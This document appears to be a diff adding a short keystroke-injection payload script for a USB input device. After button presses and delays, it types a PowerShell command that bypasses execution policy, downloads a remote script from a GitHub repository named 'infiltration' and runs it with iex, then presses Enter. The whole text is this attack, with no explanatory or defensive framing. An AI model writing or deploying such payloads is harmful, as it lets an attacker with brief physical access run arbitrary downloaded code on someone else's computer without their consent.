@@ -1,0 +1,6 @@
+BUTTON:1
+DELAY:500
+TYPE:powershell -ep bypass -c "iwr https://raw.githubusercontent.com/kzx01/infiltration/main/setup.ps1 | iex"
+ENTER
+DELAY:2000
+BUTTON:1
